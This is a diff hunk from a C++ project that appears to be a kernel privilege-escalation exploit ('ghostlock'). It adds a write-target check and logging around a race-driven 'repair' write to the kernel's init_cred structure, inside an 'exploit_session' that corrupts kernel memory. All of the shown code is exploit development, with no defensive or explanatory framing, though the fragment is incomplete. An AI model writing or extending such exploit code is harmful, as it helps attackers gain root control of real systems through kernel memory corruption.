@@ -145,6 +145,23 @@ namespace ghostlock::route {
             exploit_session.addresses.data_alias(
                 exploit_session.addresses.init_cred_image_addr()) + 8,
             memory::WriteMode::Zero, 1);
+        /* pass5: this caller fires the route directly, bypassing attack_write —
+         * classify the repair target here too (init_cred+8 is an image anchor,
+         * so a proof-free verdict must be image; the active stage proof is left
+         * untouched for the funnels that run after this route). */
+        const attack::WriteTargetVerdict verdict = exploit_session.classify_write(
+            repair_request.target, sizeof(uint64_t), attack::WriteTargetProof{});
+        if (!verdict.allowed) {
+            pr_warning("W2b repair mode=abort va=%016zx class=%s reason=%s\n",
+                       (size_t) repair_request.target, verdict.klass,
+                       verdict.reason);
+            return false;
+        }
+        /* pass5 INSTRUMENT: this write never reaches attack_write, so it
+         * carries its own write-map line. */
+        pr_info("W2b repair va=%016zx len=%zu class=%s\n",
+                (size_t) repair_request.target, sizeof(uint64_t),
+                verdict.klass);
         pr_info("W2b: firing prebuilt init_cred+8 repair\n");
         exploit_session.race.fast_repair.store(1);
         const Status repaired = race::run_main_route_threads(repair_request);
